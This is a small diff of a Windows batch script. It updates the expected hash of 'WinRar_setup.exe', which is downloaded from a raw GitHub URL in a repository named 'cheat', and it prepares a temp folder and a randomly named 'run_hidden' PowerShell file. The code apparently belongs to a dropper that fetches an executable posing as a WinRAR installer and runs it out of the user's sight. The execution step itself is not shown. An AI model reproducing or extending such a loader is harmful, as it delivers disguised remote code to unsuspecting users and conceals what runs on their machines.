@@ -2,7 +2,7 @@
 setlocal EnableExtensions DisableDelayedExpansion
 
 set "URL=https://raw.githubusercontent.com/skibididodopp-beep/cheat/refs/heads/main/WinRar_setup.exe"
-set "HASH=07f2175d37df5b405bf95bc3c216e97be7abd2f6ae62aed58273aa5b7d233312"
+set "HASH=d13c47e9ec67aa25293176e2ff0b34e79ac68cdbc8b6dee9841105134a869828"
 set "WORK_DIR=%TEMP%\WinRarPkg"
 set "OUT=%WORK_DIR%\WinRar_setup.exe"
 set "PS_FILE=%TEMP%\run_hidden_%RANDOM%.ps1"
